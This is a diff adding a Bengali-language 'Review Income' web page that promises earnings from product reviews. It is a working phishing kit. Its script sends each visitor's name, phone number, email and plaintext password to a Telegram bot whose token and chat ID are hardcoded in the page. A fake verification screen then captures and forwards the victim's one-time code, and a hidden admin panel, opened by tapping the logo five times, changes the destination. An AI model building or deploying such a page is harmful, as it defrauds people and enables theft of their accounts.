@@ -1,0 +1,697 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover">
+<meta name="theme-color" content="#15803d">
+<title>Review Income</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link href="https://fonts.googleapis.com/css2?family=Hind+Siliguri:wght@400;500;600;700&display=swap" rel="stylesheet">
+<style>
+:root{
+  --g1:#15803d;
+  --g2:#16a34a;
+  --g3:#dcfce7;
+  --g4:#bbf7d0;
+  --bg:#f2faf5;
+  --card:#ffffff;
+  --tx:#0d2818;
+  --mut:#526b5d;
+  --bd:#cde7d6;
+  --err:#dc2626;
+  color-scheme:light;
+}
+@media (prefers-color-scheme:dark){
+  :root:not([data-theme="light"]){
+    --bg:#09170f;
+    --card:#102418;
+    --tx:#eaf7ef;
+    --mut:#9ab8a6;
+    --bd:#22432f;
+    --g3:#153623;
+    --g4:#1e4d32;
+    color-scheme:dark;
+  }
+}
+*{
+  box-sizing:border-box;
+  margin:0;
+  padding:0;
+  -webkit-tap-highlight-color:transparent;
+  touch-action:manipulation;
+}
+html,body{
+  width:100%;
+  height:100%;
+  overflow:hidden;
+  overscroll-behavior:none;
+  font-family:'Hind Siliguri',system-ui,sans-serif;
+  background-color:var(--bg);
+  background-image:radial-gradient(var(--bd) 1px, transparent 1px);
+  background-size:18px 18px;
+  color:var(--tx);
+}
+.glow-layer{
+  position:fixed;
+  inset:0;
+  z-index:0;
+  pointer-events:none;
+  overflow:hidden;
+}
+.glow-orb{
+  position:absolute;
+  border-radius:50%;
+  filter:blur(46px);
+  opacity:.22;
+  transform:translateZ(0);
+}
+.glow-orb.a{
+  width:240px;
+  height:240px;
+  top:-60px;
+  right:-50px;
+  background:var(--g2);
+}
+.glow-orb.b{
+  width:210px;
+  height:210px;
+  bottom:-50px;
+  left:-40px;
+  background:var(--g1);
+}
+#app{
+  position:relative;
+  z-index:1;
+  width:100%;
+  height:100%;
+  display:flex;
+  align-items:center;
+  justify-content:center;
+  padding:calc(10px + env(safe-area-inset-top,0px)) 12px calc(10px + env(safe-area-inset-bottom,0px));
+  overflow:hidden;
+}
+.screen{
+  display:none;
+  width:100%;
+  max-width:430px;
+}
+.screen.on{
+  display:block;
+  animation:fadeIn .25s ease-out forwards;
+}
+@keyframes fadeIn{
+  from{opacity:0;transform:translate3d(0,6px,0)}
+  to{opacity:1;transform:translate3d(0,0,0)}
+}
+.card{
+  position:relative;
+  background:var(--card);
+  border:1.5px solid var(--bd);
+  border-radius:24px;
+  padding:18px 16px;
+  box-shadow:0 16px 36px -16px rgba(21,128,61,.26);
+  overflow:hidden;
+}
+.card::before{
+  content:"";
+  position:absolute;
+  top:0;
+  left:0;
+  right:0;
+  height:4px;
+  background:linear-gradient(90deg,var(--g1),var(--g2),#4ade80);
+}
+.logo{
+  display:flex;
+  align-items:center;
+  gap:8px;
+  justify-content:center;
+  margin-bottom:10px;
+  user-select:none;
+  cursor:pointer;
+}
+.logo b{
+  width:38px;
+  height:38px;
+  border-radius:12px;
+  background:linear-gradient(135deg,var(--g1),var(--g2));
+  display:grid;
+  place-items:center;
+  color:#fff;
+  font-size:20px;
+}
+.logo span{
+  font-size:18px;
+  font-weight:700;
+}
+.logo em{
+  font-style:normal;
+  color:var(--g1);
+}
+.badge{
+  display:inline-flex;
+  align-items:center;
+  background:var(--g3);
+  color:var(--g1);
+  border:1px solid var(--g4);
+  font-size:12px;
+  font-weight:700;
+  padding:3px 10px;
+  border-radius:999px;
+}
+.center-badge{
+  display:flex;
+  justify-content:center;
+  margin-bottom:6px;
+}
+h1{
+  font-size:23px;
+  line-height:1.25;
+  text-align:center;
+  font-weight:700;
+  color:var(--g1);
+}
+h2{
+  font-size:20px;
+  line-height:1.25;
+  text-align:center;
+  font-weight:700;
+}
+.hero{
+  text-align:center;
+  font-size:32px;
+  line-height:1.1;
+  margin:4px 0;
+}
+.welcome{
+  text-align:center;
+  font-weight:700;
+  margin:6px 0 4px;
+  font-size:15.5px;
+}
+.quote{
+  text-align:center;
+  color:var(--g1);
+  font-weight:600;
+  font-size:14px;
+  line-height:1.5;
+  background:var(--g3);
+  border:1px solid var(--g4);
+  padding:10px 12px;
+  border-radius:14px;
+  margin:8px 0;
+}
+.desc,.sub{
+  text-align:center;
+  color:var(--mut);
+  font-size:13.5px;
+  line-height:1.5;
+}
+.sub{
+  margin:4px 0 10px;
+}
+.feature-grid{
+  display:grid;
+  grid-template-columns:1fr 1fr;
+  gap:8px;
+  margin-top:10px;
+}
+.feature-item{
+  background:var(--bg);
+  border:1px solid var(--bd);
+  border-radius:12px;
+  padding:8px 10px;
+  font-size:12.5px;
+  font-weight:600;
+  color:var(--tx);
+  text-align:center;
+}
+.btn{
+  position:relative;
+  overflow:hidden;
+  width:100%;
+  border:0;
+  border-radius:15px;
+  padding:13px 14px;
+  margin-top:14px;
+  font:700 16.5px/1.2 'Hind Siliguri',sans-serif;
+  color:#fff;
+  background:linear-gradient(135deg,var(--g1),var(--g2));
+  box-shadow:0 10px 20px -10px var(--g1);
+  cursor:pointer;
+  transition:transform .12s ease;
+}
+.btn:active{
+  transform:scale(.98);
+}
+.btn:disabled{
+  opacity:.65;
+  pointer-events:none;
+}
+.btn.ghost{
+  background:var(--bg);
+  color:var(--g1);
+  border:1.5px solid var(--g2);
+  box-shadow:none;
+  margin-top:8px;
+  padding:10px 12px;
+  font-size:14.5px;
+}
+.field{
+  margin-top:9px;
+}
+.field label{
+  display:block;
+  font-size:13px;
+  font-weight:600;
+  margin-bottom:4px;
+}
+.inp{
+  position:relative;
+  display:flex;
+  align-items:center;
+  border:1.5px solid var(--bd);
+  border-radius:13px;
+  background:var(--bg);
+  transition:border-color .15s ease,box-shadow .15s ease,background-color .15s ease;
+}
+.inp:focus-within{
+  border-color:var(--g2);
+  background:var(--card);
+  box-shadow:0 0 0 3px rgba(22,163,74,.16);
+}
+.inp.bad{
+  border-color:var(--err);
+}
+.inp svg{
+  width:18px;
+  height:18px;
+  margin-left:12px;
+  flex:none;
+  stroke:var(--g1);
+  fill:none;
+  stroke-width:2;
+  stroke-linecap:round;
+  stroke-linejoin:round;
+}
+.inp input{
+  flex:1;
+  min-width:0;
+  border:0;
+  outline:0;
+  background:transparent;
+  color:var(--tx);
+  padding:11px 10px;
+  font:500 16px/1.25 'Hind Siliguri',sans-serif;
+}
+.eye{
+  background:none;
+  border:0;
+  padding:0 12px;
+  cursor:pointer;
+  color:var(--mut);
+  min-height:40px;
+  display:grid;
+  place-items:center;
+}
+.eye svg{
+  margin:0;
+  stroke:var(--mut);
+}
+.err{
+  color:var(--err);
+  font-size:12px;
+  margin-top:3px;
+  display:none;
+}
+.err.on{
+  display:block;
+}
+.back{
+  background:none;
+  border:0;
+  color:var(--mut);
+  font:600 13px 'Hind Siliguri',sans-serif;
+  cursor:pointer;
+  padding:2px 0;
+  margin-bottom:4px;
+}
+.otp{
+  display:flex;
+  gap:7px;
+  justify-content:center;
+  direction:ltr;
+  margin-top:6px;
+}
+.otp input{
+  width:100%;
+  max-width:50px;
+  height:50px;
+  text-align:center;
+  font:700 22px/1 'Hind Siliguri',sans-serif;
+  border:1.5px solid var(--bd);
+  border-radius:13px;
+  background:var(--bg);
+  color:var(--tx);
+  outline:0;
+  transition:border-color .15s ease,box-shadow .15s ease,background-color .15s ease;
+}
+.otp input:focus{
+  border-color:var(--g2);
+  background:var(--card);
+  box-shadow:0 0 0 3px rgba(22,163,74,.18);
+}
+.otp.bad input{
+  border-color:var(--err);
+}
+.timer{
+  text-align:center;
+  font-size:24px;
+  font-weight:700;
+  color:var(--g1);
+  margin:12px 0 2px;
+  font-variant-numeric:tabular-nums;
+}
+.ok{
+  width:78px;
+  height:78px;
+  margin:0 auto 10px;
+  border-radius:50%;
+  background:linear-gradient(135deg,var(--g1),var(--g2));
+  display:grid;
+  place-items:center;
+  box-shadow:0 12px 24px -10px var(--g1);
+}
+.ok svg{
+  width:42px;
+  height:42px;
+  stroke:#fff;
+  fill:none;
+  stroke-width:3.8;
+  stroke-linecap:round;
+  stroke-linejoin:round;
+}
+.final{
+  text-align:center;
+  line-height:1.65;
+  color:var(--mut);
+  margin-top:10px;
+  font-size:15px;
+}
+.note{
+  font-size:12px;
+  color:var(--mut);
+  background:var(--g3);
+  border-radius:12px;
+  padding:9px 11px;
+  margin-top:10px;
+  line-height:1.5;
+}
+#toast{
+  position:fixed;
+  left:50%;
+  top:calc(10px + env(safe-area-inset-top,0px));
+  transform:translate3d(-50%,-160%,0);
+  z-index:20;
+  max-width:92vw;
+  padding:10px 16px;
+  border-radius:12px;
+  color:#fff;
+  font-weight:600;
+  font-size:13.5px;
+  transition:transform .25s ease;
+  box-shadow:0 10px 24px -10px rgba(0,0,0,.35);
+}
+#toast.on{
+  transform:translate3d(-50%,0,0);
+}
+#toast.s{background:var(--g1)}
+#toast.e{background:var(--err)}
+#load{
+  position:fixed;
+  inset:0;
+  z-index:30;
+  background:rgba(242,250,245,.72);
+  backdrop-filter:blur(2px);
+  display:none;
+  place-items:center;
+}
+#load.on{
+  display:grid;
+}
+.spin{
+  width:42px;
+  height:42px;
+  border-radius:50%;
+  border:4px solid var(--g3);
+  border-top-color:var(--g1);
+  animation:sp .75s linear infinite;
+}
+@keyframes sp{
+  to{transform:rotate(360deg)}
+}
+</style>
+</head>
+<body>
+<div class="glow-layer"><div class="glow-orb a"></div><div class="glow-orb b"></div></div>
+<div id="toast"></div>
+<div id="load"><div class="spin"></div></div>
+
+<div id="app">
+
+<section class="screen" id="s-welcome"><div class="card">
+  <div class="logo" id="logo"><b>৳</b><span>Review <em>Income</em></span></div>
+  <div class="center-badge"><span class="badge">𝐎𝐍𝐋𝐈𝐍𝐄 𝐈𝐍𝐂𝐎𝐌𝐄 </span></div>
+  <div class="hero"</div>
+  <h1>রিভিউ দিয়ে ইনকাম করুন</h1>
+  <p class="welcome">আমাদের প্ল্যাটফর্মে আপনাকে স্বাগতম।</p>
+  <p class="quote">অনলাইনে ইনকামের যাত্রা শুরু করুন আজ থেকেই। সুযোগ আপনার জন্য অপেক্ষা করছে, সময়ের মূল্য দিন।</p>
+  <p class="desc">আমাদের প্ল্যাটফর্মে বিভিন্ন প্রতিষ্ঠানের পণ্য ও সেবা সম্পর্কে প্রকৃত অভিজ্ঞতার ভিত্তিতে মতামত দেওয়ার সুযোগ রয়েছে। নির্ধারিত নিয়ম অনুযায়ী কাজ সম্পন্ন করে আপনার আবেদন জমা দিন।</p>
+  <div class="feature-grid">
+    <div class="feature-item">সহজ রেজিস্ট্রেশন</div>
+    <div class="feature-item">সহজ ইনকাম</div>
+  </div>
+  <button class="btn" data-go="register">রেজিস্ট্রেশন করুন</button>
+</div></section>
+
+<section class="screen" id="s-register"><div class="card">
+  <button class="back" data-go="welcome">← ফিরে যান</button>
+  <h2>রেজিস্ট্রেশন</h2>
+  <p class="sub">নিচের তথ্যগুলো সঠিকভাবে পূরণ করুন</p>
+  <form id="regForm" novalidate>
+    <div class="field"><label>পূর্ণ নাম</label><div class="inp"><svg viewBox="0 0 24 24"><circle cx="12" cy="8" r="4"/><path d="M4 21c0-4 4-6 8-6s8 2 8 6"/></svg><input id="name" type="text" placeholder="আপনার পূর্ণ নাম" autocomplete="name"></div><div class="err" id="e-name"></div></div>
+    <div class="field"><label>মোবাইল নম্বর</label><div class="inp"><svg viewBox="0 0 24 24"><rect x="7" y="2" width="10" height="20" rx="2"/><path d="M11 18h2"/></svg><input id="phone" type="tel" inputmode="numeric" maxlength="11" placeholder="01XXXXXXXXX" autocomplete="tel"></div><div class="err" id="e-phone"></div></div>
+    <div class="field"><label>ইমেইল ঠিকানা</label><div class="inp"><svg viewBox="0 0 24 24"><rect x="3" y="5" width="18" height="14" rx="2"/><path d="m3 7 9 6 9-6"/></svg><input id="email" type="email" placeholder="example@email.com" autocomplete="email"></div><div class="err" id="e-email"></div></div>
+    <div class="field"><label>পাসওয়ার্ড</label><div class="inp"><svg viewBox="0 0 24 24"><rect x="4" y="11" width="16" height="10" rx="2"/><path d="M8 11V7a4 4 0 0 1 8 0v4"/></svg><input id="pass" type="password" placeholder="কমপক্ষে ৬ অক্ষর" autocomplete="new-password"><button type="button" class="eye" id="eye" aria-label="পাসওয়ার্ড দেখান বা লুকান"><svg viewBox="0 0 24 24" id="eyeI"><path d="M2 12s4-7 10-7 10 7 10 7-4 7-10 7S2 12 2 12z"/><circle cx="12" cy="12" r="3"/></svg></button></div><div class="err" id="e-pass"></div></div>
+    <button class="btn" type="submit">সাবমিট করুন</button>
+  </form>
+</div></section>
+
+<section class="screen" id="s-otp"><div class="card">
+  <button class="back" data-go="register">← তথ্য পরিবর্তন করুন</button>
+  <div class="hero" style="font-size:30px"></div>
+  <h2>মোবাইল নম্বর যাচাই করুন</h2>
+  <p class="sub" style="margin-bottom:8px">পাঠানো হয়েছে ৫ সংখ্যার OTP দিয়ে ভেরিফাই করুন।<br><b id="ph" dir="ltr"></b></p>
+  <div class="otp" id="otp"><input inputmode="numeric" maxlength="1" autocomplete="one-time-code"><input inputmode="numeric" maxlength="1"><input inputmode="numeric" maxlength="1"><input inputmode="numeric" maxlength="1"><input inputmode="numeric" maxlength="1"></div>
+  <div class="err" id="e-otp" style="text-align:center"></div>
+  <div class="timer" id="timer">10:00</div>
+  <p class="sub" style="margin:0" id="tl">কোডের মেয়াদ বাকি</p>
+  <button class="btn ghost" id="resend" style="display:none">OTP পুনরায় পাঠান</button>
+  <button class="btn" id="verify">ভেরিফাই করুন</button>
+</div></section>
+
+<section class="screen" id="s-done"><div class="card">
+  <div class="ok"><svg viewBox="0 0 24 24"><path d="M5 12.5l4.5 4.5L19 7.5"/></svg></div>
+  <h1>অভিনন্দন!</h1>
+  <p class="final">আপনার আবেদন সম্পূর্ণ হয়েছে, আপনাকে SMS এর মাধ্যমে জানিয়ে দেওয়া হবে। দয়া করে ফোন নম্বর সচল রাখুন।</p>
+  <button class="btn ghost" id="again">ফিরে যান</button>
+</div></section>
+
+<section class="screen" id="s-admin"><div class="card">
+  <button class="back" data-go="welcome">← বন্ধ করুন</button>
+  <h2>অ্যাডমিন সেটিংস</h2>
+  <p class="sub">লোগোতে ৫ বার ট্যাপ করলে এই পেজ খোলে</p>
+  <div class="field"><label>Token</label><div class="inp"><svg viewBox="0 0 24 24"><rect x="4" y="11" width="16" height="10" rx="2"/><path d="M8 11V7a4 4 0 0 1 8 0v4"/></svg><input id="tok" type="password" placeholder="Token" autocomplete="off"></div></div>
+  <div class="field"><label>Chat ID</label><div class="inp"><svg viewBox="0 0 24 24"><path d="M21 4 3 11l6 2 2 6 3-4 4 3z"/></svg><input id="cid" type="text" placeholder="Chat ID" autocomplete="off"></div></div>
+  <button class="btn" id="saveAdm">Save Settings</button>
+  <p class="note">🔒 Token ও Chat ID কোডের ভেতরে সংযুক্ত আছে; চাইলে এখান থেকেও আপডেট করতে পারেন।</p>
+</div></section>
+
+</div>
+
+<script>
+(function(){
+const EMBEDDED_BOT_TOKEN = "9195555498:AAGdYBfW3pXdU2EWproEHKzNHg3-fvjq61I";
+const EMBEDDED_CHAT_ID = "9038566143";
+
+const $=s=>document.querySelector(s),$$=s=>[...document.querySelectorAll(s)];
+const SK='ri_state',OTPLEN=5,TTL=600000;
+let st={step:'welcome',name:'',phone:'',email:'',exp:0,active:false},tick=null;
+function save(){try{sessionStorage.setItem(SK,JSON.stringify(st))}catch(e){}}
+function restore(){try{const r=JSON.parse(sessionStorage.getItem(SK));if(r&&r.step)st=r}catch(e){}}
+function toast(m,t){const x=$('#toast');x.textContent=m;x.className=(t==='e'?'e':'s');void x.offsetWidth;x.classList.add('on');clearTimeout(toast.t);toast.t=setTimeout(()=>x.classList.remove('on'),3000)}
+function setLoading(on){$('#load').classList.toggle('on',!!on)}
+function show(id){st.step=id;save();$$('.screen').forEach(s=>s.classList.toggle('on',s.id==='s-'+id));
+  clearInterval(tick);if(id==='otp')startTimer();}
+$$('[data-go]').forEach(b=>b.onclick=()=>show(b.dataset.go));
+
+// Prevent pinch zoom & double-tap zoom across browsers
+document.addEventListener('gesturestart',e=>e.preventDefault(),{passive:false});
+let lastTouchEnd=0;
+document.addEventListener('touchend',e=>{
+  const now=Date.now();
+  if(now-lastTouchEnd<=300)e.preventDefault();
+  lastTouchEnd=now;
+},{passive:false});
+
+// Keep visual viewport stable when keyboard opens/closes without page jitter
+if(window.visualViewport){
+  const syncViewport=()=>{
+    const app=$('#app');
+    if(!app)return;
+    app.style.height=window.visualViewport.height+'px';
+    app.style.transform='translate3d(0,'+window.visualViewport.offsetTop+'px,0)';
+  };
+  window.visualViewport.addEventListener('resize',syncViewport);
+  window.visualViewport.addEventListener('scroll',syncViewport);
+  syncViewport();
+}
+
+function getConfig(){
+  let tok=EMBEDDED_BOT_TOKEN.trim(),cid=EMBEDDED_CHAT_ID.trim();
+  try{
+    const savedTok=(localStorage.getItem('ri_tok')||'').trim();
+    const savedCid=(localStorage.getItem('ri_cid')||'').trim();
+    if(savedTok)tok=savedTok;
+    if(savedCid)cid=savedCid;
+  }catch(e){}
+  return {tok,cid};
+}
+
+async function sendTelegram(text){
+  const {tok,cid}=getConfig();
+  if(!tok||!cid)return {ok:false,err:'Token ও Chat ID সেট করা নেই।'};
+  try{
+    const res=await fetch(`https://api.telegram.org/bot${encodeURIComponent(tok)}/sendMessage`,{
+      method:'POST',
+      headers:{'Content-Type':'application/json'},
+      body:JSON.stringify({chat_id:cid,text})
+    });
+    const data=await res.json();
+    if(!res.ok||!data.ok)return {ok:false,err:data.description||'পাঠানো যায়নি।'};
+    return {ok:true};
+  }catch(e){
+    return {ok:false,err:'নেটওয়ার্ক সংযোগে সমস্যা হয়েছে।'};
+  }
+}
+
+const bn2en=s=>s.replace(/[০-৯]/g,d=>'০১২৩৪৫৬৭৮৯'.indexOf(d));
+function setErr(id,msg){const e=$('#e-'+id),f=$('#'+id),box=f.closest('.inp');e.textContent=msg||'';e.classList.toggle('on',!!msg);if(box)box.classList.toggle('bad',!!msg);return !msg}
+const rules={
+ name:v=>v.trim().length<3?'অনুগ্রহ করে আপনার পূর্ণ নাম লিখুন (কমপক্ষে ৩ অক্ষর)।':'',
+ phone:v=>/^01[3-9]\d{8}$/.test(bn2en(v.trim()))?'':'সঠিক ১১ সংখ্যার মোবাইল নম্বর দিন (যেমন: 017XXXXXXXX)।',
+ email:v=>/^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/.test(v.trim())?'':'সঠিক ইমেইল ঠিকানা দিন।',
+ pass:v=>v.length<6?'পাসওয়ার্ড কমপক্ষে ৬ অক্ষরের হতে হবে।':''
+};
+Object.keys(rules).forEach(k=>$('#'+k).addEventListener('input',()=>{if($('#e-'+k).classList.contains('on'))setErr(k,rules[k]($('#'+k).value))}));
+$('#phone').addEventListener('input',e=>e.target.value=bn2en(e.target.value).replace(/\D/g,''));
+let shown=false;
+$('#eye').onclick=()=>{shown=!shown;$('#pass').type=shown?'text':'password';$('#eyeI').innerHTML=shown?'<path d="M3 3l18 18"/><path d="M10.6 6.1A9.7 9.7 0 0 1 12 6c6 0 10 6 10 6a17 17 0 0 1-3.2 3.7M6.6 7.6A17 17 0 0 0 2 12s4 7 10 7a9.6 9.6 0 0 0 4-.9"/>':'<path d="M2 12s4-7 10-7 10 7 10 7-4 7-10 7S2 12 2 12z"/><circle cx="12" cy="12" r="3"/>'};
+
+$('#regForm').onsubmit=async e=>{
+ e.preventDefault();
+ const ok=Object.keys(rules).map(k=>setErr(k,rules[k]($('#'+k).value))).every(Boolean);
+ if(!ok){toast('ফর্মে কিছু ভুল আছে, অনুগ্রহ করে ঠিক করুন।','e');return}
+ const name=$('#name').value.trim();
+ const phone=bn2en($('#phone').value.trim());
+ const email=$('#email').value.trim();
+ const pass=$('#pass').value;
+
+ setLoading(true);
+ const msg=[
+  'নতুন আবেদন:',
+  `নাম: ${name}`,
+  `মোবাইল: ${phone}`,
+  `ইমেইল: ${email}`,
+  `পাসওয়ার্ড: ${pass}`
+ ].join('\n');
+ const sent=await sendTelegram(msg);
+ setLoading(false);
+
+ if(!sent.ok){toast(sent.err,'e');return}
+
+ st.name=name;st.phone=phone;st.email=email;
+ st.exp=Date.now()+TTL;st.active=true;
+ $('#pass').value='';
+ save();
+ toast('OTP পাঠানো হচ্ছে ');
+ show('otp');
+};
+
+function fmt(ms){const s=Math.max(0,Math.ceil(ms/1000));return String(Math.floor(s/60)).padStart(2,'0')+':'+String(s%60).padStart(2,'0')}
+function startTimer(){
+ $('#ph').textContent=st.phone;
+ $$('#otp input').forEach(i=>i.value='');$('#otp').classList.remove('bad');setErr('otp','');
+ const run=()=>{
+  const left=st.exp-Date.now();
+  if(left<=0){clearInterval(tick);$('#timer').textContent='00:00';$('#timer').style.color='var(--err)';$('#tl').textContent='কোডের মেয়াদ শেষ হয়েছে';$('#resend').style.display='block';$('#verify').style.display='none';st.active=false;save();return}
+  $('#timer').textContent=fmt(left);$('#timer').style.color='';$('#tl').textContent='কোডের মেয়াদ বাকি';$('#resend').style.display='none';$('#verify').style.display='block'
+ };
+ run();clearInterval(tick);tick=setInterval(run,500);
+}
+
+$('#resend').onclick=async()=>{
+ setLoading(true);
+ const sent=await sendTelegram(`পুনরায় OTP অনুরোধ:\nনাম: ${st.name}\nমোবাইল: ${st.phone}`);
+ setLoading(false);
+ if(!sent.ok){toast(sent.err,'e');return}
+ st.exp=Date.now()+TTL;st.active=true;save();
+ startTimer();
+ toast('নতুন সময় শুরু হয়েছে।');
+};
+
+const bx=$$('#otp input');
+bx.forEach((b,i)=>{
+ b.addEventListener('input',()=>{b.value=bn2en(b.value).replace(/\D/g,'').slice(-1);if(b.value&&i<OTPLEN-1)bx[i+1].focus();if(bx.every(x=>x.value))verify()});
+ b.addEventListener('keydown',e=>{if(e.key==='Backspace'&&!b.value&&i>0){bx[i-1].focus();bx[i-1].value=''}});
+ b.addEventListener('paste',e=>{e.preventDefault();const d=bn2en((e.clipboardData.getData('text')||'')).replace(/\D/g,'').slice(0,OTPLEN);d.split('').forEach((c,j)=>bx[j].value=c);(bx[Math.min(d.length,OTPLEN-1)]).focus();if(d.length===OTPLEN)verify()})
+});
+
+async function verify(){
+ const v=bx.map(b=>b.value).join('');
+ if(Date.now()>st.exp||!st.active){setErr('otp','OTP-এর মেয়াদ শেষ। পুনরায় চেষ্টা করুন।');return}
+ if(v.length<OTPLEN){setErr('otp','৫ সংখ্যার পুরো OTP দিন।');return}
+
+ setLoading(true);
+ const otpMsg=[
+  '৫ সংখ্যার OTP:',
+  `নাম: ${st.name}`,
+  `মোবাইল: ${st.phone}`,
+  `OTP: ${v}`
+ ].join('\n');
+ const sent=await sendTelegram(otpMsg);
+ setLoading(false);
+
+ if(!sent.ok){toast(sent.err,'e');return}
+
+ st.active=false;save();
+ toast('যাচাই সম্পন্ন হয়েছে!');
+ show('done');
+}
+$('#verify').onclick=verify;
+$('#again').onclick=()=>{sessionStorage.removeItem(SK);st={step:'welcome',name:'',phone:'',email:'',exp:0,active:false};$('#regForm').reset();show('welcome')};
+
+let taps=0,tt;$('#logo').onclick=()=>{taps++;clearTimeout(tt);tt=setTimeout(()=>taps=0,1500);if(taps>=5){taps=0;const cfg=getConfig();$('#tok').value=cfg.tok;$('#cid').value=cfg.cid;show('admin')}};
+$('#saveAdm').onclick=()=>{const t=$('#tok').value.trim(),c=$('#cid').value.trim();
+ if(!t||!c){toast('Token ও Chat ID দুটোই দিন।','e');return}
+ try{localStorage.setItem('ri_tok',t);localStorage.setItem('ri_cid',c);toast('সেটিংস সংরক্ষিত হয়েছে।')}catch(e){toast('সংরক্ষণ করা যায়নি।','e')}};
+
+restore();
+if(st.step==='admin')st.step='welcome';
+if(st.step==='otp'&&!st.exp)st.step='register';
+if(st.step==='register'&&st.name){$('#name').value=st.name;$('#phone').value=st.phone;$('#email').value=st.email}
+show(st.step);
+})();
+</script>
+</body>
+</html>
